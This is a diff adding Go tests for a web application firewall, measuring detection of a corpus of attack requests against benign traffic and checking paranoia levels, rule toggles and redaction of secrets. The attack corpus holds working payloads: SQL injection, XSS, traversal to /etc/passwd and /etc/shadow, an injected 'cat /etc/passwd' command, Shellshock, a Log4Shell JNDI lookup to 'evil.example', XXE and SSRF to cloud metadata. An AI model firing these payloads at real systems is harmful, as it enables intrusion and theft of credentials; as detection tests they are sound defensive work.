@@ -170,9 +170,250 @@ func TestScoringAndValidation(t *testing.T) {
 	if _, score = p.inspect("/", "item=%3Cscript%3E", ""); score != 5 {
 		t.Fatal("encoded match")
 	}
-	for _, raw := range []string{`{"threshold":0}`, `{"waf":"unknown"}`, `{"rules":["name:2:["]}`, `{"rules":["dup:2:x","dup:3:y"]}`, `{"exclude":["relative"]}`} {
+	for _, raw := range []string{`{"threshold":0}`, `{"waf":"unknown"}`, `{"wafParanoia":0}`, `{"wafParanoia":5}`, `{"wafCategories":["INVALID"]}`, `{"wafDisabledRules":["INVALID"]}`, `{"rules":["name:2:["]}`, `{"rules":["dup:2:x","dup:3:y"]}`, `{"exclude":["relative"]}`} {
 		if _, _, err := merge(defaults(), "*", raw); err != ErrPolicy {
-			t.Fatal("invalid WAF rule accepted")
+			t.Fatal("invalid WAF rule accepted", raw)
 		}
+	}
+}
+
+func TestWAFCorpusMeasurement(t *testing.T) {
+	p, view := resolve(map[string]string{"*": `{"waf":"block"}`}, "", "")
+	if view.Invalid {
+		t.Fatal("default policy invalid")
+	}
+	if p.WAFParanoia != 1 || p.Threshold != 5 {
+		t.Fatalf("unexpected defaults: paranoia=%d threshold=%d", p.WAFParanoia, p.Threshold)
+	}
+
+	type sample struct {
+		name    string
+		method  string
+		path    string
+		query   string
+		body    string
+		headers http.Header
+	}
+
+	attacks := []sample{
+		{name: "sqli-union", method: "GET", path: "/items", query: "id=1'+UNION+SELECT+username,password+FROM+users--"},
+		{name: "sqli-tautology", method: "POST", path: "/login", body: `{"user":"admin' OR '1'='1","pass":"x"}`},
+		{name: "sqli-time-blind", method: "GET", path: "/search", query: "q=1'+AND+SLEEP(5)--"},
+		{name: "sqli-stacked-drop", method: "POST", path: "/api/run", body: `{"id":"1; DROP TABLE users;--"}`},
+		{name: "sqli-schema-probe", method: "GET", path: "/api/data", query: "col=information_schema.tables"},
+		{name: "xss-script-tag", method: "GET", path: "/search", query: "q=<script>alert(1)</script>"},
+		{name: "xss-event-handler", method: "POST", path: "/comment", body: `{"text":"<img src=x onerror=alert(1)>"}`},
+		{name: "xss-active-uri", method: "GET", path: "/redirect", query: "next=javascript:alert(document.cookie)"},
+		{name: "xss-double-encoded", method: "GET", path: "/search", query: "q=%253Cscript%253Ealert(1)%253C/script%253E"},
+		{name: "xss-json-unicode", method: "POST", path: "/comment", body: `{"text":"\u003cscript\u003ealert(1)\u003c/script\u003e"}`},
+		{name: "lfi-traversal", method: "GET", path: "/files/../../../../etc/passwd"},
+		{name: "lfi-encoded-traversal", method: "GET", path: "/download", query: "file=%2e%2e%2f%2e%2e%2fetc%2fshadow"},
+		{name: "lfi-php-wrapper", method: "GET", path: "/view", query: "page=php://filter/convert.base64-encode/resource=index.php"},
+		{name: "rce-cmd-chain", method: "GET", path: "/ping", query: "host=127.0.0.1;cat+/etc/passwd"},
+		{name: "rce-shellshock-header", method: "GET", path: "/", headers: http.Header{"User-Agent": {"() { :; }; /bin/bash -c 'id'"}}},
+		{name: "java-log4shell-header", method: "GET", path: "/api", headers: http.Header{"X-Api-Version": {"${jndi:ldap://evil.example/a}"}}},
+		{name: "protocol-ssti", method: "GET", path: "/render", query: "tpl={{7*7}}"},
+		{name: "protocol-xxe", method: "POST", path: "/xml", body: `<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>`},
+		{name: "ssrf-cloud-metadata", method: "POST", path: "/fetch", body: `{"url":"http://169.254.169.254/latest/meta-data/"}`},
+		{name: "cookie-sqli-union", method: "GET", path: "/account", headers: http.Header{"Cookie": {"session=abc' UNION SELECT 1,2,3--"}}},
+	}
+
+	benign := []sample{
+		{name: "benign-search", method: "GET", path: "/search", query: "q=quarterly+sales+report&page=2&sort=desc"},
+		{name: "benign-json-profile", method: "POST", path: "/api/profile", body: `{"name":"Alice O'Connor","bio":"Software engineer working on union negotiations & select committees","email":"alice@example.com"}`},
+		{name: "benign-form-contact", method: "POST", path: "/contact", body: "name=Bob Smith&message=Hello, please call me at 555-0199. Thanks!"},
+		{name: "benign-browser-headers", method: "GET", path: "/dashboard", headers: http.Header{
+			"User-Agent": {"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"},
+			"Accept":     {"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"},
+			"Cookie":     {"theme=dark; session_id=9f8e7d6c5b4a"},
+		}},
+		{name: "benign-notes-json", method: "POST", path: "/api/notes", body: `{"title":"Meeting Notes (2026-12-26)","body":"Discussed 2+2=4, file paths like docs/guide.md, and CSS color: #fff;"}`},
+	}
+
+	attacksDetected := 0
+	for _, tc := range attacks {
+		matches, score := p.inspectRequest(tc.path, tc.query, tc.body, tc.headers)
+		if score >= p.Threshold {
+			attacksDetected++
+		} else {
+			t.Logf("missed attack %s: score=%d matches=%v", tc.name, score, matches)
+		}
+	}
+
+	benignFP := 0
+	for _, tc := range benign {
+		matches, score := p.inspectRequest(tc.path, tc.query, tc.body, tc.headers)
+		if len(matches) > 0 || score > 0 {
+			benignFP++
+			t.Errorf("benign false positive %s: score=%d matches=%v", tc.name, score, matches)
+		}
+	}
+
+	t.Logf("WAF corpus measurement: attacks_threshold=%d/%d benign_fp=%d/%d", attacksDetected, len(attacks), benignFP, len(benign))
+	if attacksDetected < 18 {
+		t.Fatalf("expected at least 18/%d attacks detected at threshold %d, got %d", len(attacks), p.Threshold, attacksDetected)
+	}
+	if benignFP != 0 {
+		t.Fatalf("expected 0/%d benign false positives, got %d", len(benign), benignFP)
+	}
+}
+
+func TestWAFHeadersCookiesAndMultiPassDecoding(t *testing.T) {
+	e := &Engine{layers: map[string]string{"*": `{"waf":"block"}`}, cache: map[string]*policy{}}
+
+	cases := []struct {
+		name    string
+		target  string
+		body    string
+		media   string
+		headers http.Header
+	}{
+		{
+			name:    "header-jndi",
+			target:  "/api/v1/items",
+			headers: http.Header{"X-Custom": {"${jndi:ldap://secret-leak.example/x}"}},
+		},
+		{
+			name:    "cookie-xss",
+			target:  "/profile",
+			headers: http.Header{"Cookie": {"prefs=<svg onload=alert(1)>; secret=private-cookie"}},
+		},
+		{
+			name:   "double-url-encoded-path",
+			target: "/files/%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+		},
+		{
+			name:   "json-unicode-body",
+			target: "/api/post",
+			media:  "application/json",
+			body:   `{"msg":"\u003cscript\u003ealert(1)\u003c/script\u003e","token":"private-body"}`,
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			var bodyReader io.Reader
+			if tc.body != "" {
+				bodyReader = strings.NewReader(tc.body)
+			}
+			r := httptest.NewRequest("POST", tc.target, bodyReader)
+			if tc.media != "" {
+				r.Header.Set("Content-Type", tc.media)
+			}
+			for k, vals := range tc.headers {
+				for _, v := range vals {
+					r.Header.Add(k, v)
+				}
+			}
+			w := httptest.NewRecorder()
+			if allowedRequest(e, w, r, "lab", "site", strings.TrimPrefix(r.URL.Path, "/")) {
+				t.Fatalf("expected %s to be blocked", tc.name)
+			}
+			if w.Code != http.StatusForbidden {
+				t.Fatalf("expected 403 for %s, got %d", tc.name, w.Code)
+			}
+			view := e.Events(state.Identity{Global: true}, "")
+			data, _ := json.Marshal(view)
+			if strings.Contains(string(data), "private-") || strings.Contains(string(data), "secret-leak") {
+				t.Fatalf("sensitive request data leaked into event: %s", data)
+			}
+		})
+	}
+}
+
+func TestWAFParanoiaCategoriesDisabledAndCustomLimit(t *testing.T) {
+	// Paranoia level 1 vs 2 vs 3 vs 4
+	p1, _ := resolve(map[string]string{"*": `{"waf":"block","wafParanoia":1}`}, "", "")
+	p2, _ := resolve(map[string]string{"*": `{"waf":"block","wafParanoia":2}`}, "", "")
+	p3, _ := resolve(map[string]string{"*": `{"waf":"block","wafParanoia":3}`}, "", "")
+	p4, _ := resolve(map[string]string{"*": `{"waf":"block","wafParanoia":4}`}, "", "")
+
+	if _, s := p1.inspect("/", "q=document.cookie", ""); s != 0 {
+		t.Fatalf("expected paranoia 1 not to match dom-sink, got score %d", s)
+	}
+	if _, s := p2.inspect("/", "q=document.cookie", ""); s == 0 {
+		t.Fatal("expected paranoia 2 to match dom-sink")
+	}
+	if _, s := p2.inspect("/", "q=select+name+from+users", ""); s != 0 {
+		t.Fatalf("expected paranoia 2 not to match strict SQL keywords, got score %d", s)
+	}
+	if _, s := p3.inspect("/", "q=select+name+from+users", ""); s == 0 {
+		t.Fatal("expected paranoia 3 to match strict SQL keywords")
+	}
+	if _, s := p3.inspect("/", "q=foo&&bar", ""); s != 0 {
+		t.Fatalf("expected paranoia 3 not to match strict shell metachars, got score %d", s)
+	}
+	if _, s := p4.inspect("/", "q=foo&&bar", ""); s == 0 {
+		t.Fatal("expected paranoia 4 to match strict shell metachars")
+	}
+
+	// Category toggle
+	noSQLi, _ := resolve(map[string]string{"*": `{"wafCategories":["xss"]}`}, "", "")
+	if _, s := noSQLi.inspect("/", "q=1+UNION+SELECT+1", ""); s != 0 {
+		t.Fatalf("expected sqli category disabled, got score %d", s)
+	}
+	if _, s := noSQLi.inspect("/", "q=<script>", ""); s != 5 {
+		t.Fatalf("expected xss category still enabled, got score %d", s)
+	}
+
+	// Disabled curated rule ID
+	disabledScript, _ := resolve(map[string]string{"*": `{"wafDisabledRules":["script-element"]}`}, "", "")
+	if _, s := disabledScript.inspect("/", "q=<script>", ""); s != 0 {
+		t.Fatalf("expected script-element disabled, got score %d", s)
+	}
+
+	// Custom rule limit raised from 16 to 64
+	rules64 := make([]string, 64)
+	for i := range rules64 {
+		rules64[i] = "custom-" + strings.Repeat("a", 1) + string(rune('a'+(i/26))) + string(rune('a'+(i%26))) + ":5:pattern-" + string(rune('a'+(i/26))) + string(rune('a'+(i%26)))
+	}
+	raw64, _ := json.Marshal(map[string]any{"rules": rules64})
+	if _, _, err := merge(defaults(), "*", string(raw64)); err != nil {
+		t.Fatalf("expected 64 custom rules to be accepted, got %v", err)
+	}
+	rules65 := append(rules64, "custom-extra:5:pattern-extra")
+	raw65, _ := json.Marshal(map[string]any{"rules": rules65})
+	if _, _, err := merge(defaults(), "*", string(raw65)); err != ErrPolicy {
+		t.Fatalf("expected 65 custom rules to be rejected, got %v", err)
+	}
+
+	// weaker() checks for paranoia, categories, and disabled rule IDs
+	base := defaults()
+	base.WAFParanoia = 2
+	lowerParanoia := base
+	lowerParanoia.WAFParanoia = 1
+	if !weaker(base, lowerParanoia) {
+		t.Fatal("expected lowering paranoia to be flagged as weaker")
+	}
+	higherParanoia := base
+	higherParanoia.WAFParanoia = 3
+	if weaker(base, higherParanoia) {
+		t.Fatal("expected raising paranoia not to be flagged as weaker")
+	}
+
+	fewerCategories := base
+	fewerCategories.WAFCategories = []string{"sqli"}
+	if !weaker(base, fewerCategories) {
+		t.Fatal("expected disabling a category to be flagged as weaker")
+	}
+
+	disabledRule := base
+	disabledRule.WAFDisabledRules = []string{"script-element"}
+	if !weaker(base, disabledRule) {
+		t.Fatal("expected disabling a curated rule ID to be flagged as weaker")
+	}
+
+	// Per-scope inheritance and overrides across global -> env -> app
+	layers := map[string]string{
+		"*":       `{"waf":"block","wafParanoia":2}`,
+		"lab":     `{"wafCategories":["sqli","xss"]}`,
+		"lab/app": `{"wafDisabledRules":["script-element"]}`,
+	}
+	pApp, vApp := resolve(layers, "lab", "app")
+	if vApp.Invalid || pApp.WAF != "block" || pApp.WAFParanoia != 2 || len(pApp.WAFCategories) != 2 || len(pApp.WAFDisabledRules) != 1 {
+		t.Fatalf("unexpected resolved app policy: %+v", pApp.Settings)
+	}
+	if vApp.Warning == "" {
+		t.Fatal("expected weaker warning when app disables a curated rule ID")
 	}
 }
